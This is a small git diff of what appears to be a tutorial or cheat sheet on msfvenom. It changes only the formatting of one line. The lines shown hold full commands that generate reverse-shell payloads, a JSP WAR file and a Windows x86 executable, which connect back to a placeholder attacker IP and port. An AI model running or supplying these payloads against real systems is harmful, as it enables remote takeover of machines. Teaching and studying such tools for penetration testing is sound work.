@@ -16,7 +16,7 @@ Web:
 * WAR: `msfvenom -p java/jsp_shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port  -f war > shell.war`
 
 Windows binary:
-* Windows x86: `msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x86 --platform windows -o revShell-winx86_pXXXX.exe`
+* Windows x86: **`msfvenom -p windows/shell_reverse_tcp LHOST=Attacker_IP LPORT=Attacker_Listener_Port EXITFUNC=thread -f exe -a x86 --platform windows -o revShell-winx86_pXXXX.exe`**
 
 ## Other MSFVenom options?
 There’s plenty of other options to sink your teeth into, but they’re out of the scope for this article — Here’s a little list of the most common you’ll probably use that haven’t been covered already:
